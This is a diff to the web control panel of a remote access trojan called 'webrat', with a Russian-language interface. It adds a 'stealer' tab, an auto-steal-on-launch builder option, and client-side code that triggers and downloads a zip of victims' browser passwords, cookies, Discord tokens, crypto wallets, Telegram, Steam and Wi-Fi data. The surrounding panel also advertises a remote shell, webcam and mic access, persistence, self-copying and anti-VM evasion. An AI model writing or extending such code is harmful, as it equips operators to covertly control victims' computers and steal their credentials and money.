@@ -211,6 +211,7 @@ ${item('mic', 'микрофон', href + '?tab=mic')}
 ${item('fm', 'файлы', href + '?tab=fm')}
 ${item('proc', 'процессы', href + '?tab=proc')}
 ${item('sh', 'shell', href + '?tab=sh')}
+${item('steal', 'stealer', href + '?tab=steal')}
 ${item('fun', 'fun', href + '?tab=fun')}
 </nav><div class="side-foot">${esc(user.login)}<br>${esc(c.ip)}</div></aside>`;
 }
@@ -280,7 +281,7 @@ function appPage(user, clients, users, ghostInfo) {
 <td class="fl">${/^[a-z]{2}$/.test(c.cc) ? `<img class="flag" src="https://flagcdn.com/24x18/${c.cc}.png" alt="${c.cc}">` : '—'}</td>
 <td>${esc(c.ip)}</td><td>${esc(c.tag || '—')}</td>
 <td>${esc(c.owner)}</td>
-<td>${c.ghost ? '<span class="pill">sb</span> ' : ''}<span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${c.status === 'on' ? 'online' : 'offline'}</span></td></tr>`).join('');
+<td>${c.ghost ? '<span class="pill">sb</span> ' : ''}${c.steal ? '<span class="pill">steal</span> ' : ''}<span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${c.status === 'on' ? 'online' : 'offline'}</span></td></tr>`).join('');
 
   const body = clients.length
     ? `<div class="filters">
@@ -400,6 +401,7 @@ function aboutPage(user) {
     <li>файлы: просмотр, скачивание, папки архивом, загрузка, создание, удаление</li>
     <li>процессы с иконками и закрытием</li>
     <li>shell</li>
+    <li>stealer: пароли браузеров, куки, токены, кошельки, wi-fi</li>
     <li>fun: запуск файла, обои, ссылки, фейк-окна, громкость, буфер, мышь</li>
     <li>права администратора, автозапуск, планировщик, копирование себя, watchdog</li>
     <li>самовосстановление автозапуска, задач и файла, если их снесли</li>
@@ -476,6 +478,10 @@ function builderPage(user, tab) {
   <label class="fld"><span>куда копировать</span><select id="copydir">${DIRS.map((d) => `<option value="${esc(d)}">${esc(d)}</option>`).join('')}</select></label>
   <label class="fld"><span>имя файла после копии</span><input id="copyname" type="text" value="webrat.exe"></label>
   <div class="out">клиент скопируется по выбранному пути, запустит копию и закроет оригинал. автозапуск и задачи ставятся уже на копию, оригинал нигде не прописывается</div>
+
+  <h3 style="margin-top:22px">авто steal</h3>
+  <label class="sw"><input type="checkbox" id="autosteal"><span class="sw-i"></span><span class="sw-l">собирать при запуске</span></label>
+  <div class="out">клиент сразу собирает данные и держит архив на сервере, пока не скачаешь: клиенты → клиент → stealer → скачать zip. после скачивания архив удаляется</div>
 
   <h3 style="margin-top:22px">анти виртуал</h3>
   <label class="sw"><input type="checkbox" id="vm" checked><span class="sw-i"></span><span class="sw-l">не запускаться на виртуалке</span></label>
@@ -573,7 +579,7 @@ icoFile.onchange = () => {
 };
 
 const KEY = 'webrat.builder';
-const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm'];
+const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm', 'autosteal'];
 const TEXTS = ['name', 'tag', 'webhook', 'taskname', 'wdname', 'copyname'];
 const SELECTS = ['copydir'];
 
@@ -632,6 +638,7 @@ document.getElementById('go').onclick = async () => {
       copydir: document.getElementById('copydir').value,
       copyname: document.getElementById('copyname').value,
       vm: document.getElementById('vm').checked,
+      autosteal: document.getElementById('autosteal').checked,
       icon
     })
   });
@@ -857,6 +864,15 @@ function clientPage(user, c, tab) {
   const sh = `<div class="sh" id="out">готов</div>
 <div class="sh-in"><input id="cmd" placeholder="whoami"><button class="btn pri" id="run">выполнить</button></div>`;
 
+  const steal = `<div class="rd-bar">
+<button class="btn pri" id="sgo">steal</button>
+<span class="pill" id="sstate">нет данных</span></div>
+<div class="card" style="max-width:460px">
+  <div class="out" id="sout">нажми steal — соберёт пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и систему в zip</div>
+  <a class="btn pri wide" id="sdl" download style="display:none;margin-top:10px">скачать zip</a>
+  <div class="out" style="margin-top:10px">архив лежит на сервере и удаляется сразу после скачивания</div>
+</div>`;
+
   const fun = `<div class="fun-grid">
 <div class="card">
   <h3>запустить файл</h3>
@@ -912,7 +928,7 @@ function clientPage(user, c, tab) {
 </div>
 </div>`;
 
-  const body = tab === 'fm' ? fm : tab === 'sh' ? sh : tab === 'fun' ? fun : tab === 'cam' ? cam : tab === 'mic' ? mic : tab === 'proc' ? proc : rd;
+  const body = tab === 'fm' ? fm : tab === 'sh' ? sh : tab === 'steal' ? steal : tab === 'fun' ? fun : tab === 'cam' ? cam : tab === 'mic' ? mic : tab === 'proc' ? proc : rd;
 
   return head(c.host, user.accent, user.snow !== false) + `<body><div class="app">${clientSidebar(user, c, tab)}<main>
 <header class="top">
@@ -1390,6 +1406,58 @@ async function run() {
 
 document.getElementById('run').onclick = run;
 shInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` : ''}
+${tab === 'steal' ? `
+const sgo = document.getElementById('sgo');
+const sstate = document.getElementById('sstate');
+const sout = document.getElementById('sout');
+const sdl = document.getElementById('sdl');
+let sT = null;
+
+function sshow(s) {
+  clearTimeout(sT);
+  if (s.state === 'run') {
+    sstate.textContent = 'сбор…';
+    sout.textContent = 'загрузка…';
+    sdl.style.display = 'none';
+    sT = setTimeout(spoll, 2000);
+    return;
+  }
+  if (s.state === 'ready') {
+    sstate.textContent = (s.size / 1048576).toFixed(2) + ' мб';
+    sout.textContent = 'архив готов, скачай — после скачивания он удалится с сервера';
+    sdl.style.display = 'block';
+    sdl.href = api('/steal/file?t=' + Date.now());
+    return;
+  }
+  if (s.state === 'error') {
+    sstate.textContent = 'ошибка';
+    sout.textContent = s.msg || 'не удалось собрать';
+    sdl.style.display = 'none';
+    return;
+  }
+  sstate.textContent = 'нет данных';
+  sout.textContent = 'нажми steal — соберёт пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и систему в zip';
+  sdl.style.display = 'none';
+}
+
+async function spoll() {
+  const r = await fetch(api('/steal')).then((x) => x.json()).catch(() => null);
+  if (r) sshow(r);
+}
+
+sgo.onclick = async () => {
+  sshow({ state: 'run' });
+  await fetch(api('/steal'), { method: 'POST' }).catch(() => {});
+  spoll();
+};
+
+sdl.onclick = () => { setTimeout(() => sshow({ state: 'none' }), 4000); };
+
+if (!online) {
+  sstate.textContent = 'офлайн';
+  sout.textContent = 'клиент офлайн — собрать нельзя, но ранее собранный архив можно скачать';
+}
+spoll();` : ''}
 ${tab === 'fun' ? `
 const funOut = (id, s) => { const el = document.getElementById(id); if (el) el.textContent = s; };
 
